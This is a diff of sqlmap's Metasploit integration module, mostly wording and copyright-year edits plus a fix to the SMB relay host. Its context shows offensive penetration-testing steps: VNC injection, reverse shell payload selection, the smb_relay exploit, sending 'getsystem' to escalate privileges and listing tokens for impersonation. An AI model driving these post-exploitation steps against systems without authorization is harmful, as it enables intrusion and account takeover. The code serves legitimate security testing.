@@ -1,7 +1,7 @@
 #!/usr/bin/env python
 
 """
-Copyright (c) 2006-2026 sqlmap developers (https://sqlmap.org)
+Copyright (c) 2006-2027 sqlmap developers (https://sqlmap.org)
 See the file 'LICENSE' for copying permission
 """
 
@@ -196,7 +196,7 @@ class Metasploit(object):
 
             if Backend.isDbms(DBMS.MYSQL):
                 debugMsg = "by default MySQL on Windows runs as SYSTEM "
-                debugMsg += "user, it is likely that the VNC "
+                debugMsg += "user, so it is likely that the VNC "
                 debugMsg += "injection will be successful"
                 logger.debug(debugMsg)
 
@@ -204,7 +204,7 @@ class Metasploit(object):
                 choose = True
 
                 warnMsg = "by default PostgreSQL on Windows runs as "
-                warnMsg += "postgres user, it is unlikely that the VNC "
+                warnMsg += "postgres user, so it is unlikely that the VNC "
                 warnMsg += "injection will be successful"
                 logger.warning(warnMsg)
 
@@ -245,11 +245,11 @@ class Metasploit(object):
                     elif not isDigit(choice):
                         logger.warning("invalid value, only digits are allowed")
 
-                    elif int(choice) < 1 or int(choice) > 2:
-                        logger.warning("invalid value, it must be 1 or 2")
+                    elif int(choice) < 1 or int(choice) > 3:
+                        logger.warning("invalid value, it must be 1, 2 or 3")
 
         if self.connectionStr.startswith("reverse_http") and _payloadStr != "windows/meterpreter":
-            warnMsg = "Reverse HTTP%s connection is only supported " % ("S" if self.connectionStr.endswith("s") else "")
+            warnMsg = "reverse HTTP%s connection is only supported " % ("S" if self.connectionStr.endswith("s") else "")
             warnMsg += "with the Meterpreter payload. Falling back to "
             warnMsg += "reverse TCP"
             logger.warning(warnMsg)
@@ -343,6 +343,7 @@ class Metasploit(object):
 
     def _forgeMsfCliCmdForSmbrelay(self):
         self._prepareIngredients(encode=False)
+        self.lhostStr = self.lhostStr or self.localIP  # Note: SMB service is local even in case of a bind connection
 
         if kb.oldMsf:
             self._cliCmd = "%s windows/smb/smb_relay PAYLOAD=%s" % (self._msfCli, self.payloadConnStr)
@@ -478,10 +479,10 @@ class Metasploit(object):
 
             send_all(proc, "getsystem\n")
 
-            infoMsg = "displaying the list of available Access Tokens. "
+            infoMsg = "displaying the list of available access tokens. "
             infoMsg += "Choose which user you want to impersonate by "
             infoMsg += "using incognito's command 'impersonate_token' if "
-            infoMsg += "'getsystem' does not success to elevate privileges"
+            infoMsg += "'getsystem' fails to elevate privileges"
             logger.info(infoMsg)
 
             send_all(proc, "list_tokens -u\n")
